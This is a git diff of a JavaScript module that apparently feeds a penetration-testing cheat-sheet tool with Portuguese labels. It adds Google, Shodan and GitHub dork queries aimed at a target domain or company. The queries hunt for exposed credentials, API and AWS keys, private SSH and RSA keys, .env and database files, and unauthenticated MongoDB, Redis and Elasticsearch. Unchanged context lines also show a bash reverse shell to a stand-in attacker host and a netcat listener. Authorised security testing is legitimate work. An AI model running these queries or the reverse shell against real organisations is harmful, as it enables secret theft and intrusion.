@@ -3,12 +3,13 @@
 // input field at the top of the page.
 
 export const RECON_VARIABLES = [
-  { id: 'domain', label: 'Domínio', placeholder: 'example.com', default: 'example.com' },
-  { id: 'url',    label: 'URL completa', placeholder: 'https://example.com', default: 'https://example.com' },
-  { id: 'host',   label: 'Host/IP', placeholder: '203.0.113.10', default: '203.0.113.10' },
-  { id: 'port',   label: 'Porta', placeholder: '443', default: '443' },
-  { id: 'wordlist', label: 'Wordlist', placeholder: '/usr/share/seclists/...', default: '/usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt' },
-  { id: 'output', label: 'Pasta de saída', placeholder: './recon', default: './recon' }
+  { id: 'domain',  label: 'Domínio',      placeholder: 'example.com',       default: 'example.com' },
+  { id: 'company', label: 'Empresa/Org',  placeholder: 'Acme Corp',          default: 'Acme Corp' },
+  { id: 'url',     label: 'URL completa', placeholder: 'https://example.com', default: 'https://example.com' },
+  { id: 'host',    label: 'Host/IP',      placeholder: '203.0.113.10',        default: '203.0.113.10' },
+  { id: 'port',    label: 'Porta',        placeholder: '443',                  default: '443' },
+  { id: 'wordlist',label: 'Wordlist',     placeholder: '/usr/share/seclists/...', default: '/usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt' },
+  { id: 'output',  label: 'Pasta de saída', placeholder: './recon',           default: './recon' }
 ]
 
 export const RECON_GROUPS = [
@@ -108,6 +109,98 @@ export const RECON_GROUPS = [
       { name: 'reverse shell (bash)', desc: 'TCP reverse shell', cmd: "bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'" },
       { name: 'listener (nc)', desc: 'Catch reverse shell', cmd: 'nc -lvnp 4444' },
       { name: 'python http server', desc: 'Servir arquivos rapidamente', cmd: 'python3 -m http.server 8000' }
+    ]
+  },
+
+  // ── Google Dorks ────────────────────────────────────────────────────────────
+  {
+    id: 'dorks-discovery',
+    title: 'Google Dorks — Discovery',
+    items: [
+      { name: 'site principal', desc: 'Índice do domínio no Google', cmd: 'site:{{domain}}' },
+      { name: 'sem www', desc: 'Subdomínios exceto www', cmd: 'site:{{domain}} -www' },
+      { name: 'painéis admin', desc: 'Páginas de administração', cmd: 'site:{{domain}} inurl:admin OR inurl:administrator OR inurl:dashboard OR inurl:cpanel' },
+      { name: 'login pages', desc: 'Páginas de autenticação', cmd: 'site:{{domain}} inurl:login OR inurl:signin OR inurl:auth OR inurl:sso' },
+      { name: 'APIs e endpoints', desc: 'Rotas de API expostas', cmd: 'site:{{domain}} inurl:api OR inurl:v1 OR inurl:v2 OR inurl:graphql OR inurl:rest' },
+      { name: 'documentação', desc: 'Swagger, Redoc, OpenAPI', cmd: 'site:{{domain}} inurl:swagger OR inurl:openapi OR inurl:redoc OR inurl:api-docs' },
+      { name: 'portais internos', desc: 'Portais e intranets', cmd: 'site:{{domain}} inurl:portal OR inurl:intranet OR inurl:internal' },
+      { name: 'index of', desc: 'Directory listing', cmd: 'site:{{domain}} intitle:"index of /" OR intitle:"directory listing"' },
+      { name: 'redirect params', desc: 'Parâmetros de redirecionamento (Open Redirect)', cmd: 'site:{{domain}} inurl:redirect= OR inurl:return= OR inurl:next= OR inurl:url= OR inurl:goto=' },
+      { name: 'IDs em GET', desc: 'Parâmetros de ID suspeitos (SQLi/IDOR)', cmd: 'site:{{domain}} inurl:.php?id= OR inurl:?page= OR inurl:?user= OR inurl:?item=' },
+      { name: 'subdomínios por cert', desc: 'Subdomínios indexados via certificado', cmd: 'site:*.{{domain}}' },
+      { name: 'upload/download', desc: 'Funcionalidades de upload', cmd: 'site:{{domain}} inurl:upload OR inurl:download OR inurl:attach OR inurl:file=' },
+    ]
+  },
+  {
+    id: 'dorks-sensitive',
+    title: 'Google Dorks — Arquivos Sensíveis',
+    items: [
+      { name: 'PDFs e documentos', desc: 'Documentos públicos', cmd: 'site:{{domain}} filetype:pdf OR filetype:docx OR filetype:xlsx' },
+      { name: 'arquivos de config', desc: 'Configurações expostas', cmd: 'site:{{domain}} filetype:env OR filetype:cfg OR filetype:conf OR filetype:ini' },
+      { name: 'backups', desc: 'Arquivos de backup/dump', cmd: 'site:{{domain}} filetype:bak OR filetype:backup OR filetype:sql OR filetype:dump' },
+      { name: 'logs', desc: 'Arquivos de log acessíveis', cmd: 'site:{{domain}} filetype:log OR filetype:txt inurl:log' },
+      { name: 'credenciais no texto', desc: 'Credenciais expostas em páginas', cmd: 'site:{{domain}} intext:"password" OR intext:"passwd" OR intext:"api_key" OR intext:"secret"' },
+      { name: 'chaves de API', desc: 'API keys e tokens', cmd: 'site:{{domain}} intext:"api_key" OR intext:"apikey" OR intext:"access_token" OR intext:"bearer"' },
+      { name: 'AWS credentials', desc: 'Credenciais AWS expostas', cmd: 'site:{{domain}} intext:"AKIA" OR intext:"aws_access_key" OR intext:"aws_secret_key"' },
+      { name: 'erros de aplicação', desc: 'Stack traces e erros expostos', cmd: 'site:{{domain}} intext:"stack trace" OR intext:"error on line" OR intext:"fatal error" OR intext:"syntax error"' },
+      { name: 'phpinfo', desc: 'PHP info exposto', cmd: 'site:{{domain}} intext:"phpinfo()" OR intitle:"PHP Version" OR inurl:phpinfo.php' },
+      { name: 'git exposto', desc: 'Repositório .git acessível', cmd: 'site:{{domain}} inurl:"/.git" OR inurl:"/.git/config"' },
+      { name: 'wp-config', desc: 'Config WordPress exposta', cmd: 'site:{{domain}} inurl:wp-config.php OR inurl:wp-config.txt' },
+      { name: 'DB strings', desc: 'Strings de conexão de banco', cmd: 'site:{{domain}} intext:"DB_PASSWORD" OR intext:"DB_HOST" OR intext:"DATABASE_URL" OR intext:"connection string"' },
+    ]
+  },
+  {
+    id: 'dorks-tech',
+    title: 'Google Dorks — Tecnologia / CMS',
+    items: [
+      { name: 'WordPress', desc: 'Detectar WordPress', cmd: 'site:{{domain}} inurl:wp-content OR inurl:wp-includes OR intext:"Powered by WordPress"' },
+      { name: 'WordPress login', desc: 'Painel WP-Admin', cmd: 'site:{{domain}} inurl:wp-login.php OR inurl:wp-admin' },
+      { name: 'WordPress plugins vuln', desc: 'Plugins WordPress indexados', cmd: 'site:{{domain}} inurl:wp-content/plugins/' },
+      { name: 'Drupal / Joomla', desc: 'CMS alternativos', cmd: 'site:{{domain}} "Drupal" OR "Joomla" OR inurl:administrator/index.php' },
+      { name: 'Spring Boot Actuator', desc: 'Endpoints Actuator expostos', cmd: 'site:{{domain}} inurl:/actuator OR inurl:/actuator/env OR inurl:/actuator/heapdump' },
+      { name: 'Laravel debug', desc: 'Debug mode Laravel ativo', cmd: 'site:{{domain}} intext:"Laravel" intext:"APP_DEBUG" OR intitle:"Whoops!" intext:"{{domain}}"' },
+      { name: 'Django / Python', desc: 'Debug Django exposto', cmd: 'site:{{domain}} intext:"Django" intext:"DebugToolbar" OR intext:"Traceback (most recent call"' },
+      { name: 'Kibana', desc: 'Painel Kibana exposto', cmd: 'site:{{domain}} inurl:kibana OR intitle:"Kibana"' },
+      { name: 'Jenkins', desc: 'Painel CI/CD Jenkins', cmd: 'site:{{domain}} inurl:jenkins OR intitle:"Dashboard [Jenkins]"' },
+      { name: 'Jira / Confluence', desc: 'Ferramentas Atlassian', cmd: 'site:{{domain}} inurl:jira OR inurl:confluence OR intitle:"Jira"' },
+      { name: 'Grafana', desc: 'Dashboard Grafana', cmd: 'site:{{domain}} inurl:grafana OR intitle:"Grafana"' },
+      { name: 'Elasticsearch exposto', desc: 'Elasticsearch acessível', cmd: 'site:{{domain}} intitle:"Elasticsearch" OR inurl:/_cat/indices OR inurl:/_nodes' },
+    ]
+  },
+  {
+    id: 'dorks-shodan',
+    title: 'Shodan Dorks',
+    items: [
+      { name: 'hostname básico', desc: 'Todos os hosts do domínio', cmd: 'hostname:{{domain}}' },
+      { name: 'painel de admin', desc: 'Títulos de painel de admin', cmd: 'hostname:{{domain}} http.title:"Dashboard" OR http.title:"Admin"' },
+      { name: 'porta 8080', desc: 'Serviços em porta alternativa', cmd: 'hostname:{{domain}} port:8080' },
+      { name: 'porta 8443', desc: 'HTTPS alternativo', cmd: 'hostname:{{domain}} port:8443' },
+      { name: 'MongoDB exposto', desc: 'MongoDB sem autenticação', cmd: 'hostname:{{domain}} port:27017 MongoDB' },
+      { name: 'Redis exposto', desc: 'Redis sem autenticação', cmd: 'hostname:{{domain}} port:6379 Redis' },
+      { name: 'Elasticsearch', desc: 'Elasticsearch sem auth', cmd: 'hostname:{{domain}} port:9200 Elasticsearch' },
+      { name: 'SSL por domínio', desc: 'Hosts por Common Name do cert', cmd: 'ssl.cert.subject.cn:"{{domain}}"' },
+      { name: 'org + país', desc: 'Infraestrutura por organização', cmd: 'org:"{{company}}" country:BR' },
+      { name: 'org + SSH', desc: 'SSH exposto na infra', cmd: 'org:"{{company}}" port:22' },
+      { name: 'org + HTTP 200', desc: 'Servidores web ativos', cmd: 'org:"{{company}}" http.status:200' },
+      { name: 'panéis FTP/Telnet', desc: 'Serviços legados expostos', cmd: 'org:"{{company}}" port:21 OR port:23' },
+    ]
+  },
+  {
+    id: 'dorks-github',
+    title: 'GitHub Dorks',
+    items: [
+      { name: 'passwords no GitHub', desc: 'Credenciais de domínio em repos', cmd: 'site:github.com "{{domain}}" password OR passwd OR secret OR credential' },
+      { name: 'API keys', desc: 'Chaves de API expostas', cmd: 'site:github.com "{{domain}}" api_key OR apikey OR "api-key" OR access_token' },
+      { name: 'chaves privadas', desc: 'Chaves RSA/PEM em repos públicos', cmd: 'site:github.com "{{domain}}" "BEGIN RSA PRIVATE KEY" OR "BEGIN EC PRIVATE KEY" OR "BEGIN PGP PRIVATE KEY"' },
+      { name: 'tokens', desc: 'Tokens de acesso expostos', cmd: 'site:github.com "{{domain}}" token OR "Authorization:" OR "Bearer"' },
+      { name: '.env em repos', desc: 'Arquivos .env da organização', cmd: 'site:github.com org:{{company}} filename:.env' },
+      { name: 'config.php', desc: 'Arquivos PHP de configuração', cmd: 'site:github.com org:{{company}} filename:config.php DB_PASSWORD OR DB_HOST' },
+      { name: 'secrets.yml', desc: 'Arquivos de segredos Rails/YAML', cmd: 'site:github.com org:{{company}} filename:secrets.yml OR filename:database.yml' },
+      { name: 'cloud credentials', desc: 'Credenciais AWS/GCP/Azure', cmd: 'site:github.com org:{{company}} "AKIA" OR "aws_secret" OR "client_secret" OR "AZURE_CLIENT"' },
+      { name: 'conexão DB', desc: 'Strings de conexão a banco', cmd: 'site:github.com org:{{company}} "postgresql://" OR "mysql://" OR "mongodb://" OR "redis://"' },
+      { name: 'CI/CD secrets', desc: 'Secrets em workflows GitHub Actions', cmd: 'site:github.com org:{{company}} filename:.github/workflows secret OR password OR key' },
+      { name: 'SSH keys', desc: 'Chaves SSH em arquivos de config', cmd: 'site:github.com org:{{company}} filename:id_rsa OR filename:id_ed25519' },
+      { name: 'Dockerfiles com creds', desc: 'Credenciais hardcoded em Dockerfiles', cmd: 'site:github.com org:{{company}} filename:Dockerfile ENV password OR secret OR key' },
     ]
   }
 ]
